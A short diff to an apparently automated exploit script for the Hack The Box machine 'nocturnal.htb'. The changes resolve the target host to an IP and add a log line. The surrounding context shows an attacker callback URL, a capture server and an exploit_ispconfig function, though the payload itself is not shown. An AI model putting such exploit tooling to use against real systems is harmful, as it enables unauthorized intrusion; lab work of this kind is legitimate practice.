@@ -20,7 +20,8 @@ import xml.etree.ElementTree as ET
 
 import requests
 
-TARGET = os.environ.get("TARGET", "nocturnal.htb")
+TARGET_HOST = os.environ.get("TARGET", "nocturnal.htb")
+TARGET = socket.gethostbyname(TARGET_HOST)
 BASE = "http://" + TARGET
 CALLBACK = "http://nocturnal-attacker:8000"
 EXPECTED = {
@@ -330,6 +331,7 @@ def exploit_ispconfig(password: str) -> str:
     return output.group(1)
 
 def main():
+    print(f"INFO: public HTTP entry uses literal target IP {TARGET}:80", flush=True)
     capture_server = start_capture()
     tunnel = None
     try:
